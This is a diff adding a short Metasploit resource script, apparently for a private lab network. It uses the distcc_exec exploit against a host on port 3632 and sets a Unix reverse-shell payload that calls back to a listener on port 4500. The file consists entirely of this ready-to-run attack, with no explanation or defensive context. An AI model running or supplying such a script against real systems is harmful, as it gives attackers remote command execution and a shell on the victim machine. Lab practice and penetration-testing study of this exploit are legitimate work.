@@ -1,0 +1,7 @@
+use exploit/unix/misc/distcc_exec
+set RHOSTS 192.168.56.101
+set RPORT 3632
+set PAYLOAD cmd/unix/reverse
+set LHOST 192.168.56.102
+set LPORT 4500
+run
